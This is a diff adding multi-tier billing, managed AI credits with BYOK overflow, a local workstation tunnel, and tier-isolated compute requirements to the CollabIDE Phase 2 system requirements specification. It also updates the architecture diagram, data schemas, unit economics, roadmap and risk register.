+FR-89: Zero-Setup Managed AI Credits, Model Routing & Seamless BYOK Overflow
+================================================================================
+```
+
+### 1. User Story
+*As a professional developer signing up for CollabIDE Cloud, I want Tab Autocomplete, Antigravity Agent Mode, and Claude/Gemini models to work immediately out of the box using included tier credits — with the freedom to overflow seamlessly to my own BYOK keys or local Ollama whenever I choose.*
+
+### 2. Granular Functional Breakdown
+* **FR-89.1 (One-Click Credit Source Selector):** Settings toggle allowing per-workspace choice between: `Managed Credits (Auto-Fallback to BYOK)`, `Managed Credits Only (Hard Stop at Cap)`, `BYOK Only (Ghost-Key Vault)`, and `Local Workstation Model (Ollama/vLLM via Tunnel)`.
+* **FR-89.2 (Real-Time Cost & Token Attribution Widget):** Status bar & `/cost` popover displaying session token count (input, output, cache-read savings), estimated USD / credit burn, remaining monthly tier balance, and breakdown by model/subagent.
+* **FR-89.3 (Team Pooled Budget Governance):** Organization admins configure monthly team credit pools, per-developer soft warning thresholds (80%), hard spend caps, and approved model allowlists (e.g., restrict Enterprise repos to ZDR-verified models only).
+
+### 3. Acceptance Criteria
+* [ ] **AC-89.1:** A newly registered Pro user opens a workspace and invokes Sidebar Agent + Tab Autocomplete in < 10 seconds without pasting a single external API key.
+* [ ] **AC-89.2:** Live `/cost` meter reconciles to within 0.1% of the double-entry credit ledger (`SDR-15`).
+
+---
+
+```
+================================================================================
+FR-90: Local Workstation Companion Tunnel UI & Hybrid Cloud/Local Switcher
+================================================================================
+```
+
+### 1. User Story
+*As a developer who owns a powerful laptop or GPU desktop, I want to pair my local machine to CollabIDE's browser IDE via `collabide-tunnel` so I can run my local `claude` CLI, `agy` CLI, Docker stack, and private repos from any browser while collaborating live with teammates.*
+
+### 2. Granular Functional Breakdown
+* **FR-90.1 (Guided Device Pairing & Tunnel Manager):** Dashboard "Connect Local Machine" wizard generating a 1-line install/pair command (`npx collabide-tunnel login --dir .`), displaying connected online/offline machines, hardware specs (CPU/RAM/GPU), allowed directories, and 1-click remote revoke.
+* **FR-90.2 (Seamless Cloud <-> Local Workspace Switching):** Workspaces clearly display a compute badge (`Cloud Firecracker VM` vs. `Local Tunnel: MacBook-Pro`), sharing identical Monaco, Yjs, Terminal, Git, LSP, Mission Control, and SFU Huddle UX.
+
+### 3. Acceptance Criteria
+* [ ] **AC-90.1:** Pairing a local workstation via Device Code OAuth exposes the chosen local directory in the browser IDE within 10s; revoking the device from the Dashboard immediately terminates the mTLS tunnel within < 1s.
+
+---
+
+```
+================================================================================
+FR-91: Multi-Tier Subscription Management, Live Quota Dashboard & Billing Portal
+================================================================================
+```
+
+### 1. User Story
+*As an individual developer or engineering manager, I want clear visibility into my plan tier (Free / Pro / Team / Enterprise), real-time cloud VM compute hours, storage usage, AI credits, and team seats, with self-serve upgrades, downgrades, and spending caps.*
+
+### 2. Granular Functional Breakdown
+* **FR-91.1 (Live Usage & Entitlement Dashboard):** Real-time meters for Compute Hours (vCPU-hrs), Storage GB, Managed AI Credits, Active Warm Sandboxes, and Team Seats, updated within 60 seconds of consumption.
+* **FR-91.2 (Self-Serve Tier Transitions & Graceful Downgrades):** Instant plan upgrades via Stripe Checkout/Customer Portal propagate updated ticket entitlements within < 5 seconds (next ticket refresh). Downgrading from Pro -> Free preserves all user repositories and snapshots in read-only/exportable object storage for 30 days (zero sudden data deletion!).
+* **FR-91.3 (Community Self-Hosted Bypass):** When deployed under `BILLING_MODE=self_hosted` (Profile A FYP / self-hosted teams), all SaaS paywalls and Stripe UI surfaces hide cleanly, presenting local server hardware resource monitors instead.
+
+### 3. Acceptance Criteria
+* [ ] **AC-91.1:** Upgrading a Free account to Pro via webhook immediately unlocks Firecracker MicroVM warm pool scheduling (`pro-warm-pool`) and increases `/swarm` worker limit on the very next session ticket.
+
+---
+
+## 8. Granular Non-Functional Requirements & Engineering SLAs (NFR-56 – NFR-76)
 
 ```
 ================================================================================
@@ -1858,6 +2026,11 @@ NFR-63 through NFR-74: Media QoS, Sandbox Security, AI Latency, Crypto & Governa
   - Profile B 100k WebSocket Simulation (1 hour on AWS EKS Spot): **< \$5.00 USD** (detailed math in Section 10).
 * **NFR-74 (Legal/ToS Compliance, Immutable Auditability & Right-to-Erasure):**
   - Strict enforcement against consumer OAuth subscription pooling (`Section 3.4`); append-only structured audit log recording every agent tool call, hook decision, permission grant, RBAC change, and Ghost-Key egress event (redacting code/secrets per `NFR-23`, `NFR-26`); complete cryptographic deletion/right-to-erasure across MongoDB, ScyllaDB, Redis, S3 snapshots, Transcripts, and Knowledge Items within 24 hours of workspace/account deletion.
+* **NFR-75 (Multi-Tenant Compute Tier Isolation & Noisy-Neighbor SLA Protection — `SDR-17`):**
+  - Free, Pro, Team, and Enterprise sandboxes MUST execute on strictly separated Kubernetes NodePools / KVM host groups; 100% saturation of the `free-burstable` pool MUST produce **< 1% P99 latency degradation** on Pro/Team/Enterprise workloads; Pro/Team Firecracker Warm Pool availability SLA ≥ **99.9%** with automatic horizontal node scaling via Karpenter.
+* **NFR-76 (Financial Ledger ACID Consistency, Idempotent Metering & Anti-Abuse Controls):**
+  - Double-entry credit ledger (`SDR-15`) MUST guarantee zero negative balances and 100% idempotency on retried usage/Stripe webhook events (`idempotencyKey` unique index).
+  - **Free-Tier Anti-Abuse & Anti-Cryptomining Defense:** Mandatory email + GitHub/phone/risk-score verification before provisioning cloud Free-tier compute (Local Companion Tunnel remains frictionless); eBPF/cgroup telemetry automatically flags sustained >95% CPU + stratum/mining-pool DNS/TLS patterns or port-scanning bursts inside Free sandboxes, suspending abusive containers within 30 seconds and logging forensic evidence.
 
 ---
 
@@ -1872,9 +2045,9 @@ flowchart TD
         K6["Distributed k6 / Rust Load Fleet (10-12 Spot Nodes, Multi-IP, 100k Virtual Users)"]
     end
 
-    subgraph ControlPlane["2. Stateless Control Plane (REST / HTTPS)"]
-        API["Control Plane API Fleet (Auth, RBAC, OAuth Vault, RS256/EdDSA Ticket Mint, Workspace CRUD)"]
-        MongoMeta["MongoDB Atlas (Users, Workspaces, KMS-Encrypted BYOK Vault, Audit Logs)"]
+    subgraph ControlPlane["2. Stateless Control Plane, Entitlements & Billing (REST / HTTPS)"]
+        API["Control Plane API Fleet (Auth, RBAC, Tier Entitlements, Stripe Webhooks, Ticket Mint)"]
+        MongoMeta["MongoDB Atlas / Ledger DB (Users, Workspaces, BYOK Vault, Double-Entry Credit Ledger, Audit)"]
     end
 
     subgraph IngressTier["3. Hyperscale L4/L7 Ingress & Routing"]
@@ -1898,22 +2071,23 @@ flowchart TD
         ObjStore["S3 / R2 Object Store (Compacted Yjs Snapshots, MicroVM Images, Artifacts, Recordings)"]
     end
 
-    subgraph ComputePlane["7. Off-Hot-Path Agentic Compute Sandbox Plane"]
-        SbxGw["Sandbox Gateway (Channels 0x04-0x0A Multiplexer + Warm Pool Scheduler)"]
-        Sandbox["Isolated Workspace Sandbox (Docker/gVisor Demo OR Firecracker MicroVM Prod)"]
+    subgraph ComputePlane["7. Off-Hot-Path Multi-Tier Compute & Hybrid Tunnel Plane"]
+        SbxGw["Sandbox Gateway (Channels 0x04-0x0A Mux + Tier Pool Scheduler: Free / Pro / Team / BYOC)"]
+        Sandbox["Tier-Isolated Cloud Sandbox (Free gVisor Docker OR Pro/Team Firecracker MicroVM)"]
+        LocalTunnel["Local Workstation Companion Tunnel (collabide-tunnel: Zero-Cloud-VM Hybrid Compute)"]
         AgentD["collab-agentd (Native Core + claude CLI + agy CLI + Hooks + MCP + Subagents + Worktrees)"]
         VfsBridge["vfs-crdt-bridge (inotify + Minimal Myers Diff + Echo Suppression)"]
         LangTools["PTY Host + LSP Mux + DAP Mux + OpenVSX Remote ExtHost + Ripgrep"]
         BrowserPool["Sandboxed Chromium CDP Pool (Browser Subagent + Live Stream + WebM Recorder)"]
-        GhostProxy["Ghost-Key Egress Credential Proxy (Zero Sandbox Secrets, Domain Firewall, Spend Cap)"]
-        ExtAPIs["Upstream External APIs (Anthropic, Gemini, OpenAI, GitHub, Remote MCP)"]
+        GhostProxy["Ghost-Key Egress Proxy & Managed Commercial AI Gateway (Credit Ledger, Failover, ZDR, BYOK)"]
+        ExtAPIs["Upstream External APIs (Anthropic/Bedrock, Gemini/Vertex, OpenAI, GitHub, Remote MCP)"]
     end
 
     subgraph ObsTier["8. Observability & Telemetry"]
         Otel["Prometheus + Grafana + OpenTelemetry Collector (Latency Heatmaps, Event-Loop Lag, Token Cost)"]
     end
 
-    Browser -->|"1. HTTPS Auth & Ticket Mint"| API
+    Browser -->|"1. HTTPS Auth & Tier Ticket Mint"| API
     API <--> MongoMeta
     Browser & K6 -->|"2. WSS /ws/v3?roomId=X (Channels 0x01-0x03, 0x09)"| NLB
     NLB --> Envoy
@@ -1928,13 +2102,14 @@ flowchart TD
 
     Browser <-->|"3. WSS /sandbox/v3 (Channels 0x04-0x08, 0x0A)"| SbxGw
     SbxGw <--> Sandbox
+    LocalTunnel -.->|"Outbound mTLS Reverse Tunnel"| SbxGw
     Sandbox --- AgentD
     Sandbox --- VfsBridge
     Sandbox --- LangTools
     VfsBridge <-->|"Internal mTLS Binary CRDT Sync"| Pod1
     AgentD <-->|"CDP Control & Screencast"| BrowserPool
     AgentD & LangTools -->|"Opaque Nonce Only (169.254.170.2:8443)"| GhostProxy
-    GhostProxy -->|"Real API/Git Headers (TLS 1.3)"| ExtAPIs
+    GhostProxy -->|"Commercial API / BYOK / ZDR Headers (TLS 1.3)"| ExtAPIs
 
     Pod1 & PodN & Envoy & SFU & GhostProxy -.-> Otel
 ```
@@ -2075,6 +2250,10 @@ All WebSocket payloads over both `/ws/v3` (Realtime Sync Tunnel) and `/sandbox/v
    - `artifacts`: `{ artifactId, conversationId, roomId, path, type, summary, userFacing, requestFeedback, approvedByUserId, approvedAt, contentHash, inlineComments: [{ id, range, authorId, body, resolved }] }`
    - `knowledge_items`: `{ kiId, scope: "project|user", roomId, title, summary, tags, markdownContent, sourceConversationIds, updatedAt }`
    - `vault_credentials`: `{ credentialId, ownerUserId, provider: "anthropic|gemini|openai|github|mcp", accountLabel, encryptedKeyBlob, encryptedDataKeyKms, keyVersion, last4Masked, spendCapUsd, createdAt }`
+4. **Commercial Multi-Tier Subscription, Credit Ledger & Device Tunnel Records (`tenant_subscriptions`, `credit_ledger_entries`, `companion_tunnels` — `SDR-15`–`SDR-17`):**
+   - `tenant_subscriptions`: `{ tenantId, planTier: "free|pro|team|enterprise", stripeCustomerId, stripeSubId, seatsCount, computePool, includedCreditsMicroUsd, byokOverflowEnabled, zdrRequired, periodStart, periodEnd, status }`
+   - `credit_ledger_entries`: `{ entryId (Snowflake), tenantId, workspaceId, idempotencyKey, entryType: "grant|reserve|settle|release|overage_charge", amountMicroUsd (int64), balanceAfterMicroUsd (int64), modelId, inputTokens, outputTokens, cachedTokens, createdAt }`
+   - `companion_tunnels`: `{ deviceId, ownerUserId, deviceName, osArch, allowedRoots: [string], certFingerprintSha256, status: "online|offline", lastHeartbeatAt }`
 
 ---
 
@@ -2110,6 +2289,16 @@ All WebSocket payloads over both `/ws/v3` (Realtime Sync Tunnel) and `/sandbox/v
   1. **Benchmark Run A (Mandatory 100k Concurrency Proof — < \$5 USD):** 100,000 stateful WSS users editing Yjs CRDT + Chat + Presence + simulated Agent/Terminal streams.
   2. **Benchmark Run B (Dedicated Compute & Media Stress Proof — < \$3 USD):** 100 concurrent active workspace sandboxes (LSP + PTY + `vfs-crdt-bridge` + mock/local LLM `collab-agentd` + 20 Chromium CDP sessions) + 500 concurrent SFU voice/video participants proving complete decoupling and zero impact on CRDT P99 latency.
 
+### 10.4 Commercial SaaS Unit Economics & Gross Margin Viability Model
+By combining **15-minute Firecracker auto-hibernation** (`NFR-66`), **Local Companion Tunnels (\$0 cloud VM cost for Free/hybrid users, `SDR-16`)**, **prompt caching (up to 80% token savings, `FR-87.3`)**, and **tier-isolated compute pools (`SDR-17`)**, CollabIDE Cloud achieves sustainable software-industry gross margins across all tiers:
+
+| Tier | Retail Price | Typical Monthly Cloud COGS per Active User (Compute + Storage + SFU + Included AI Credits) | Est. Gross Margin | Economic Safeguard |
+| :--- | :--- | :--- | :--- | :--- |
+| **Free (`Starter / Edu`)** | \$0/mo | ~\$0.15–\$0.45/mo (mostly hibernated burstable Docker + Local Tunnel \$0 VM + capped starter fast-tier credits) | Loss-leader acquisition funnel | Hard 30 hr/mo burstable cap, 10-min auto-hibernate, unlimited Local Tunnel offload, anti-mining kill switch (`NFR-76`). |
+| **Pro (`Solo Dev`)** | ~\$20/mo | ~\$1.80 Firecracker compute (~120 active hrs @ \$0.015/hr) + \$0.40 S3/NVMe + \$0.30 SFU + \$6.00–\$8.00 managed AI credit budget = **~\$8.50–\$10.50** | **~48%–58%** (higher when users use BYOK/Local Tunnel) | Double-entry credit cap (`SDR-15`), prompt caching, seamless BYOK overflow. |
+| **Team (`Eng Teams`)** | ~\$45/seat/mo | ~\$3.50 dedicated Firecracker compute + \$1.00 storage/cache + \$0.80 SFU/E2EE + \$12.00–\$15.00 pooled AI credits = **~\$17.30–\$20.30** | **~55%–62%** | Shared team build caches reduce VM wake/build time; per-seat spend controls. |
+| **Enterprise / Campus** | Custom (e.g., \$75+/seat or BYOC license) | Customer pays own cloud compute & Bedrock/Vertex LLM tokens in BYOC mode; CollabIDE hosts Control Plane/Support | **~75%–85%** | BYOC eliminates cloud COGS variance; annual committed contracts. |
+
 ---
 
 ## 11. Phased Implementation Roadmap, Verification Matrix & Risk Register
@@ -2124,8 +2313,8 @@ All WebSocket payloads over both `/ws/v3` (Realtime Sync Tunnel) and `/sandbox/v
 | **Sprint 4** | **Debugging, Extensions & Governance** | `FR-65`, `FR-66`, `FR-67`, `FR-69` | Visual DAP debugger (`launch.json`), OpenVSX marketplace with Web Worker + Remote Extension Hosts, Test Explorer, Room Leader capability bitmask & Exam Mode. |
 | **Sprint 5** | **Ghost-Key Proxy, Native Agent Core & Editor AI** | `SDR-11`, `SDR-12`, `FR-70`–`FR-72`, `FR-86`, `FR-87`, `NFR-67`, `NFR-68` | Zero-exposure Ghost-Key Egress Proxy, Antigravity Tab/Supercomplete/Jump/Import, `Ctrl+I` Inline Command, Code Lenses, Sidebar Chat/Planning Mode, `@`-mentions, Checkpoints/Rewind, `/compact`. |
 | **Sprint 6** | **Mission Control, Artifacts, Browser Subagent & `claude`/`agy` CLIs** | `SDR-13`, `SDR-14`, `FR-73`–`FR-76`, `NFR-69`, `NFR-74` | Antigravity 2.0 Mission Control + Auxiliary Pane, Structured Artifacts w/ inline comments + `Proceed` + Generative UI, Chromium CDP Browser Subagent w/ human handoff, unmodified `claude` & `agy` CLI execution (PTY + `stream-json`/ACP). |
-| **Sprint 7** | **Multi-Agent Orchestration & Customization Ecosystem** | `FR-77`–`FR-85`, `FR-88` | Subagents (`inherit|share|branch`), `/swarm` + Swarm Overview, `run_workflow` DAGs, Rules (`AGENTS.md`/`CLAUDE.md`/`GEMINI.md`), Skills, Plugins/Accounts/MCP Apps, `hooks.json`, MCP Hub, Cron/Sidecars, Knowledge Items. |
-| **Sprint 8** | **EKS 100k Benchmark, Chaos Testing & Firecracker Hardening** | `SDR-03`, `SDR-05` (Firecracker), `NFR-60`, `NFR-62`, `NFR-65`, `NFR-66`, `NFR-71`, `NFR-73` | Full AWS EKS Spot 100k concurrency run (30+ min plateau, P99 < 50ms, < \$5/hr), chaos pod-kill verification, exported Grafana portfolio case study & FYP defense dry-run. |
+| **Sprint 7** | **Multi-Agent Orchestration, Customizations & Local Tunnel** | `SDR-16`, `FR-77`–`FR-85`, `FR-88`, `FR-90` | Subagents (`inherit\|share\|branch`), `/swarm` + Swarm Overview, `run_workflow` DAGs, Rules (`AGENTS.md`/`CLAUDE.md`/`GEMINI.md`), Skills, Plugins/Accounts/MCP Apps, `hooks.json`, MCP Hub, Cron/Sidecars, KIs, `collabide-tunnel` local workstation bridge. |
+| **Sprint 8** | **Multi-Tier SaaS Engine, EKS 100k Benchmark & Firecracker** | `SDR-03`, `SDR-05` (Firecracker), `SDR-15`, `SDR-17`, `FR-89`, `FR-91`, `NFR-60`, `NFR-62`, `NFR-65`, `NFR-66`, `NFR-71`, `NFR-73`, `NFR-75`, `NFR-76` | Managed Commercial AI Gateway + double-entry credit ledger, tier-isolated compute pools, Stripe usage metering (with `self_hosted` bypass), full AWS EKS Spot 100k concurrency run (30+ min plateau, P99 < 50ms, < \$5/hr), chaos pod-kill verification & Grafana report export. |
 
 ---
 
@@ -2154,7 +2343,9 @@ All WebSocket payloads over both `/ws/v3` (Realtime Sync Tunnel) and `/sandbox/v
 | **RSK-06** | **AWS Spot Node Reclamation Mid-Session or Mid-Benchmark** | Medium | `aws-node-termination-handler` catches 2-minute EC2 Spot warning -> triggers `preStop` `system:pod_draining` staged client migration + synchronous Yjs flush to MongoDB/S3 (`NFR-59.5`, `NFR-61.3`). |
 | **RSK-07** | **Runaway Agent Infinite Loop Burning User's LLM API Budget** | High | Ghost-Key Egress Proxy enforces real-time streaming token accounting and a hard dollar/token circuit breaker (`SDR-12.5`) completely outside the agent's control, paired with `MAX_INVOCATIONS` loop caps. |
 | **RSK-08** | **Profile A Single-VM Memory Exhaustion During Live FYP Defense** | Medium | Composable Docker Compose profiles (`--profile core` < 3.5GB RAM vs. `--profile agentic` < 7.2GB RAM), lazy LSP start/10-min idle reap (`SDR-10.4`), and 3-min Chromium idle pool reclaim (`SDR-13.5`). |
+| **RSK-09** | **Free-Tier Cryptomining, Bot Farms & Noisy-Neighbor Compute Abuse** | High | Strictly isolated `free-burstable` Kubernetes NodePool (`SDR-17`, `NFR-75`), mandatory account risk verification for cloud VMs (keeping Local Tunnel open), eBPF sustained-CPU + mining-pool DNS/stratum auto-kill within 30s (`NFR-76`), and hard 30 hr/mo compute cap. |
+| **RSK-10** | **Concurrent Multi-Agent Credit Double-Spend or Billing Drift** | High | Two-phase ACID double-entry micro-USD ledger (`SDR-15.2`) reserving estimated max tokens atomically pre-flight and settling exact usage post-stream with idempotent Stripe usage metering (`NFR-76`). |
 
 ---
 
-*End of CollabIDE Phase 2 Exhaustive System Design Requirements Specification (SRS v3.0 — ISO/IEC/IEEE 29148:2018)*
+*End of CollabIDE Phase 2 Exhaustive System Design Requirements Specification (SRS v3.1 — ISO/IEC/IEEE 29148:2018)*
